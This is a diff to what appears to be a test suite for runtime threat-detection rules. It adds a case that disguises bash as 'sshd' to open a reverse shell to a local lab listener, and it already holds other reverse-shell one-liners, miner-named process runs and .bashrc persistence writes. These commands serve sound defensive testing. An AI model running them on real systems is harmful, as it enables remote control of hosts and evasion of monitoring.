@@ -83,6 +83,30 @@ def listener(address):
     return server.getsockname()[1]
 
 
+def real_sshd(address):
+    """One connection to the system sshd, as any login attempt from the Internet."""
+    with socket.socket() as probe:
+        probe.bind((address, 0))
+        port = probe.getsockname()[1]
+    key = f"{LAB}/sshd_key"
+    run(["/usr/bin/ssh-keygen", "-q", "-t", "ed25519", "-N", "", "-f", key])
+    write(f"{LAB}/sshd_config", f"ListenAddress {address}:{port}\nHostKey {key}\nPidFile none\n", owner="root")
+    os.makedirs("/run/sshd", mode=0o755, exist_ok=True)
+    server = subprocess.Popen(["/usr/sbin/sshd", "-D", "-f", f"{LAB}/sshd_config"])
+    try:
+        for _ in range(20):
+            try:
+                with socket.create_connection((address, port), timeout=5) as peer:
+                    assert peer.recv(4) == b"SSH-"
+                return port
+            except ConnectionRefusedError:
+                time.sleep(0.5)
+        raise RuntimeError("the lab sshd did not answer")
+    finally:
+        server.terminate()
+        server.wait(10)
+
+
 def connect(address, port):
     code = ("import socket,sys\ns=socket.socket()\ns.setblocking(False)\n"
             f"s.connect_ex(('{address}',{port}))\n")
@@ -117,6 +141,7 @@ def cases():
     since = int(time.time()) - 1
     address = primary_address()
     shell_port, loop_port, out_port = listener(address), listener("127.0.0.1"), listener(address)
+    fake_port, sshd_port = listener(address), real_sshd(address)
 
     as_user("./xmrig; ./xmrigx; true")
     as_user("./tgstratpos stratum+tcp://pool.invalid:1; ./tgstratneg https://example.invalid; true")
@@ -128,6 +153,8 @@ def cases():
     as_user(f"timeout 10 /bin/bash -c '/bin/bash -i >& /dev/tcp/{address}/{shell_port} 0>&1'; true")
     as_user(f"timeout 10 /bin/bash -c '/bin/bash -i >& /dev/tcp/127.0.0.1/{loop_port} 0>&1'; true")
     as_user(f"echo probe > /dev/tcp/{address}/{out_port}; true")
+    binary("/bin/bash", f"{LAB}/fake/sshd")
+    as_user(f"timeout 10 {LAB}/fake/sshd -c '{LAB}/fake/sshd -i >& /dev/tcp/{address}/{fake_port} 0>&1'; true")
     as_user(f"echo x | /usr/bin/tee -a {HOME}/.bashrc; true")
     as_user(f"echo x | /usr/bin/tee {WORK}/bashrc.txt; true")
     as_user(f"echo x | /usr/bin/tee {LAB}/world/.zshrc", user="nobody")
@@ -182,6 +209,8 @@ def cases():
         ("exec from /dev/shm", shm, field("proc.name", "tgshmexec"), True),
         ("shm rule, work dir", shm, field("proc.name", "tgworkexec"), False),
         ("reverse shell", revshell, field("fd.sport", shell_port), True),
+        ("shell renamed sshd", revshell, field("fd.sport", fake_port), True),
+        ("connection accepted by sshd", revshell, field("fd.sport", sshd_port), False),
         ("loopback redirect", revshell, field("fd.sport", loop_port), False),
         ("stdout-only probe", revshell, field("fd.sport", out_port), False),
         ("CI appends .bashrc", persist, field("fd.name", f"{HOME}/.bashrc"), True),
